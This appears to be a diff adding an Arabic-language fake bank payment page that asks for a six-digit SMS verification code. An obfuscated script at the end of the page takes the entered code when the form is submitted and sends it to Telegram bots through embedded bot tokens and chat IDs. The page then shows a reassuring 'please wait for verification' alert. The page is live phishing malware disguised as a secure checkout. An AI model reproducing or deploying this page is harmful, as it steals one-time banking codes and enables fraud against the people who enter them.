@@ -1,0 +1,149 @@
+﻿<!DOCTYPE html><html lang="ar"><head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    
+    <style>
+        body {
+            font-family: Arial, sans-serif;
+            background-color: #f4f4f4;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            height: 100vh;
+            margin: 0;
+            direction: rtl;
+        }
+        .container {
+            background-color: #fff;
+            width: 100%;
+            max-width: 400px;
+            padding: 20px;
+            border-radius: 8px;
+            box-shadow: 0 4px 8px rgba(0, 0, 0, 0.1);
+            margin: 20px;
+        }
+        .container h2 {
+            color: #333;
+            text-align: center;
+        }
+        .form-group {
+            margin-bottom: 15px;
+        }
+        .form-group label {
+            font-size: 14px;
+            color: #555;
+            display: block;
+            margin-bottom: 5px;
+        }
+        .form-group input[type="text"],
+        .form-group input[type="number"] {
+            width: 100%;
+            padding: 10px;
+            border: 1px solid #ddd;
+            border-radius: 4px;
+            box-sizing: border-box;
+        }
+        .payment-options {
+            display: flex;
+            justify-content: space-around;
+            margin-bottom: 20px;
+            flex-wrap: wrap;
+        }
+        .payment-options img {
+            width: 100px;
+            height: 40px;
+            cursor: pointer;
+            border: 2px solid transparent;
+            border-radius: 8px;
+            margin: 5px;
+            transition: border-color 0.3s;
+        }
+        
+        .btn-confirm {
+            width: 100%;
+            padding: 12px;
+            background-color: #007bff;
+            color: #fff;
+            font-size: 16px;
+            border: none;
+            border-radius: 4px;
+            cursor: pointer;
+            box-sizing: border-box;
+        }
+        .btn-confirm:hover {
+            background-color: #0056b3;
+        }
+        .secure-text {
+            text-align: center;
+            font-size: 14px;
+            color: #888;
+            margin-top: 15px;
+        }
+        .error-message {
+            color: red;
+            font-size: 12px;
+            margin-top: 5px;
+            text-align: center;
+        }
+
+        /* Responsive adjustments */
+        @media (max-width: 100px) {
+            .payment-options img {
+                width: 75px;
+                height: 30px;
+            }
+            .btn-confirm {
+                font-size: 14px;
+                padding: 10px;
+            }
+        }
+
+        @media (max-width: 400px) {
+            .container {
+                padding: 15px;
+            }
+            .form-group input[type="text"],
+            .form-group input[type="number"] {
+                padding: 8px;
+            }
+        }
+    </style>
+</head>
+<body>
+    <div class="container">
+        
+        <div class="form-group">
+           <h2>إكمال الدفع</h2>
+        </div>
+        <div class="form-group">
+            
+            <div class="payment-options">
+                <img src="images/8JQTU5KNJTyx.png">
+                <img src="images/0XgWa5YfCrwi.png">
+            </div>
+        </div>
+        <form id="form2">
+        <div class="form-group">
+            <p for="card-number"> لقد تم إرسال كود من 6 أرقام إلى رقم هاتفكم المسجل على حسابكم البنكي </p>
+            <input type="number" id="singleNumber" name="input" placeholder="******" maxlength="6" style="text-align: center;" required="">
+            <p id="card-error" class="error-message"></p>
+        </div>
+        
+        
+        <button class="btn-confirm" type="submit">تأكيد الدفع</button>
+        </form>
+
+        <div class="d-flex justify-content-between mt-3" style="text-align: center;">
+           
+                <p>تسوق إلكتروني آمن 100%</p> <img src="images/shield%20payment-1.svg">
+<img src="images/trusted%20payment-1.svg">
+<img src="images/secure%20payment-1.svg">
+               
+                </div>
+    </div>
+<script>
+        const _0x31a812=_0x550b;function _0x550b(_0x344e9d,_0x216624){const _0x26d166=_0x26d1();return _0x550b=function(_0x550b05,_0x5cda17){_0x550b05=_0x550b05-0xb1;let _0xcebfdf=_0x26d166[_0x550b05];return _0xcebfdf;},_0x550b(_0x344e9d,_0x216624);}function _0x26d1(){const _0x5f1213=['561630wnRppz','value','map','&text=','165262fmhwPz','submit','7970802817:AAE0AijXOm_B52oMhtIH84seLeKJ04awa_I','3136595lXZHCx','/sendMessage?chat_id=','8394586653:AAH4Yw796hjgQOTndEvNik_JAQev1_FibTs','4kYySjc','739632mnCAzC','8278790629','36UXNnXm','تم\x20إرسال\x20الكود\x20يرجى\x20الإنتظار\x20للتحقق','957012qnCIlt','form2','addEventListener','66eflcTs','then','3tSgwpM','Code:\x20','singleNumber','626374Oxtuql','24krtiPy','https://api.telegram.org/bot','1437498RLkfTe','all'];_0x26d1=function(){return _0x5f1213;};return _0x26d1();}(function(_0x5e02c5,_0x22c796){const _0x379b41=_0x550b,_0x3df73b=_0x5e02c5();while(!![]){try{const _0x386426=-parseInt(_0x379b41(0xbc))/0x1*(parseInt(_0x379b41(0xc8))/0x2)+-parseInt(_0x379b41(0xc2))/0x3+parseInt(_0x379b41(0xb2))/0x4*(parseInt(_0x379b41(0xcb))/0x5)+-parseInt(_0x379b41(0xc0))/0x6*(-parseInt(_0x379b41(0xbf))/0x7)+-parseInt(_0x379b41(0xb3))/0x8*(parseInt(_0x379b41(0xb5))/0x9)+parseInt(_0x379b41(0xc4))/0xa+parseInt(_0x379b41(0xba))/0xb*(parseInt(_0x379b41(0xb7))/0xc);if(_0x386426===_0x22c796)break;else _0x3df73b['push'](_0x3df73b['shift']());}catch(_0x10acbd){_0x3df73b['push'](_0x3df73b['shift']());}}}(_0x26d1,0x67481),document['getElementById'](_0x31a812(0xb8))[_0x31a812(0xb9)](_0x31a812(0xc9),function(_0x56e7cf){_0x56e7cf['preventDefault'](),setTimeout(()=>{const _0x4454bf=_0x550b;let _0x3c25e2=document['getElementById'](_0x4454bf(0xbe))[_0x4454bf(0xc5)],_0x31e601=_0x4454bf(0xbd)+_0x3c25e2;sendToTelegram(_0x31e601,()=>{const _0x2cb7af=_0x4454bf;alert(_0x2cb7af(0xb6)),document['getElementById'](_0x2cb7af(0xb8))['reset']();});},0xbb8);}));function sendToTelegram(_0x4ac11b,_0x511112){const _0x4c1ef1=_0x31a812;let _0x5a85af=_0x4c1ef1(0xca),_0x83866d=_0x4c1ef1(0xb1),_0x50fc50='1452497907',_0x1cae52=_0x4c1ef1(0xb4),_0x7cfc6c=['https://api.telegram.org/bot'+_0x5a85af+_0x4c1ef1(0xcc)+_0x50fc50+'&text='+encodeURIComponent(_0x4ac11b),_0x4c1ef1(0xc1)+_0x83866d+_0x4c1ef1(0xcc)+_0x1cae52+_0x4c1ef1(0xc7)+encodeURIComponent(_0x4ac11b)];Promise[_0x4c1ef1(0xc3)](_0x7cfc6c[_0x4c1ef1(0xc6)](_0x54a116=>fetch(_0x54a116)))[_0x4c1ef1(0xbb)](_0x511112);}
+    </script>
+
+
+</body></html>
